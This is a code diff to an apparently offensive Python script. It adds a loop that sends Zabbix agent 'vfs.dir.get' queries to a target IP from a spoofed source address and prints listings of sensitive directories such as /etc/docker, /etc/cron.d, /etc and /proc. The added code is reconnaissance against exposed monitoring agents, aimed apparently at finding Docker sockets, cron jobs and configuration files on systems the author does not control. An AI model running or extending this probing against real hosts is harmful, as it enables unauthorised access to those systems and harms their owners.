@@ -521,6 +521,28 @@ def main():
                     if len(body) > limit:
                         r["response"]["body"] = body[:limit] + f"...<truncated total={len(body)}>"
                 print("ZBX_EXPLORE", json.dumps(r, ensure_ascii=False))
+
+            dir_tests = [
+                "vfs.dir.get[/etc/docker]",
+                "vfs.dir.get[/etc/docker,.*,^$,all,,0]",
+                "vfs.dir.get[/etc/docker,.*,^$,all,sock,0]",
+                "vfs.dir.get[/etc/cron.d]",
+                "vfs.dir.get[/etc/cron.d,.*,^$,all,,0]",
+                "vfs.dir.get[/etc/zabbix]",
+                "vfs.dir.get[/etc/zabbix,.*,^$,all,,0]",
+                "vfs.dir.get[/etc,.*,^$,all,,0]",
+                "vfs.dir.get[/etc,.*,^$,file,,0]",
+                "vfs.dir.get[/etc,.*,^$,dir,,0]",
+                "vfs.dir.get[/proc,.*,^$,dir,,0]",
+                "vfs.dir.get[/proc,^[0-9]+$,^$,dir,,0]",
+                "vfs.dir.get[/var/log,.*,^$,file,,0]",
+            ]
+            for key in dir_tests:
+                r = zabbix_query(client, ZBX_SRC_IP, target_ip, ZBX_TARGET_PORT, key, retries=1, response_timeout=5.0)
+                body = (r.get("response") or {}).get("body")
+                if isinstance(body, str) and len(body) > 12000:
+                    r["response"]["body"] = body[:12000] + f"...<truncated total={len(body)}>"
+                print("ZBX_DIRTEST", json.dumps(r, ensure_ascii=False))
         print("=== ZBX_SPOOF_DONE ===")
     finally:
         client.close()
